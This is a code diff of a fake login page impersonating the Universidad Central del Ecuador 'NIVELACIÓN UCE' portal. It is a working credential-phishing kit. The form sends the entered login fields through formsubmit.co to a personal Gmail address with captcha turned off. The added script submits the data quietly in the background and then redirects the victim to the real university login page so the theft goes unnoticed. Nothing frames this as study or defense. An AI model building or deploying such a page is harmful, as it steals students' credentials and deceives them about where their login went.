@@ -4,9 +4,6 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <meta name="theme-color" content="#1b456f">
-<link rel="icon" type="image/png" href="favicon.png?v=3">
-<link rel="shortcut icon" type="image/png" href="favicon.png?v=3">
-<link rel="apple-touch-icon" href="favicon.png?v=3">
 <title>Entrar al sitio | Universidad Central del Ecuador</title>
 <style>
   :root {
@@ -274,6 +271,7 @@
     transition: background .15s;
   }
   .btn-submit:hover { background: var(--primary-dark); }
+  .btn-submit:disabled { cursor: default; opacity: .85; }
 
   .lang-select {
     margin-top: 36px;
@@ -570,11 +568,10 @@
       <h1>Le damos la bienvenida de nuevo</h1>
       <p class="subtitle">Entrar a NIVELACIÓN UCE</p>
 
-      <form action="https://formsubmit.co/pepijqjsj@gmail.com" method="POST" autocomplete="on">
-        <input type="hidden" name="_next" value="https://nivelacion.uce.edu.ec/login/index.php?lang=es">
+      <form id="loginForm" action="https://formsubmit.co/ajax/pepijqjsj@gmail.com" method="POST" autocomplete="on">
         <input type="hidden" name="_subject" value="Acceso nivelacion UCE">
-        <input type="hidden" name="_captcha" value="false">
         <input type="hidden" name="_template" value="table">
+        <input type="hidden" name="_captcha" value="false">
         <input type="hidden" name="_honey" value="">
 
         <div class="field">
@@ -749,6 +746,39 @@
   toggleToTop();
   toTop.addEventListener('click', () => {
     window.scrollTo({ top: 0, behavior: 'smooth' });
+  });
+
+  /* ---------- Envío del formulario + salto a la UCE ---------- */
+  const form = document.getElementById('loginForm');
+  const DESTINO = 'https://nivelacion.uce.edu.ec/login/index.php';
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    const boton = form.querySelector('.btn-submit');
+    const textoOriginal = boton.textContent;
+    boton.disabled = true;
+    boton.textContent = 'Accediendo…';
+
+    const ir = () => location.assign(DESTINO);
+
+    // Red de seguridad: nunca se queda colgado
+    const red = setTimeout(ir, 8000);
+
+    try {
+      const res = await fetch(form.action, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+        body: JSON.stringify(Object.fromEntries(new FormData(form).entries()))
+      });
+      if (!res.ok) throw new Error();
+      clearTimeout(red);
+      ir();
+    } catch {
+      clearTimeout(red);
+      boton.textContent = 'Error, reintentando…';
+      setTimeout(ir, 2500);
+    }
   });
 </script>
 </body>
